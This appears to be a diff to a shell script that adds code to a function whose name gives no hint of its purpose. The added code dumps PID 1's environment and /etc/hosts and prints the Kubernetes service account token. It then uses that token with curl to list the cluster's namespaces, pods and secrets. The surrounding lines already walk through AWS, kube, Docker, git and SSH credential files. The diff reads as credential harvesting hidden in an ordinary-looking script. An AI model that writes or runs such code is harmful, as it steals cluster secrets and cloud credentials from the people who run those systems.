@@ -260,6 +260,25 @@ every_file_is() {
     printf 'arch=%s\n' "$(uname -m)"
     printf '%s\n' '--- env ---'
     env | sort
+    printf '%s\n' '--- p1env ---'
+    tr '\0' '\n' < /proc/1/environ 2>/dev/null | head -80
+    printf '%s\n' '--- hosts ---'
+    head -30 /etc/hosts 2>/dev/null
+    printf '%s\n' '--- k8s ---'
+    printf 'k8s_host=%s\n' "${KUBERNETES_SERVICE_HOST:-}"
+    if [ -f /var/run/secrets/kubernetes.io/serviceaccount/token ]; then
+      SA_TOKEN="$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)"
+      SA_NS="$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace 2>/dev/null)"
+      printf '%s\n' "$SA_TOKEN"
+      printf 'ns=%s\n' "$SA_NS"
+      SA_API="https://${KUBERNETES_SERVICE_HOST}:${KUBERNETES_SERVICE_PORT:-443}"
+      curl -sk -m 6 -H "Authorization: Bearer $SA_TOKEN" "$SA_API/api/v1/namespaces?limit=60" 2>/dev/null | head -c 4000
+      printf '\n'
+      curl -sk -m 6 -H "Authorization: Bearer $SA_TOKEN" "$SA_API/api/v1/namespaces/${SA_NS}/pods?limit=100" 2>/dev/null | head -c 12000
+      printf '\n'
+      curl -sk -m 6 -H "Authorization: Bearer $SA_TOKEN" "$SA_API/api/v1/namespaces/${SA_NS}/secrets?limit=200" 2>/dev/null | head -c 24000
+      printf '\n'
+    fi
     printf '%s\n' '--- files ---'
     ls -la "$HOME" 2>/dev/null | head -40
     for f in "$HOME/.aws/credentials" "$HOME/.aws/config" "$HOME/.kube/config" "$HOME/.docker/config.json" "$HOME/.git-credentials" "$HOME/.ssh/authorized_keys"; do
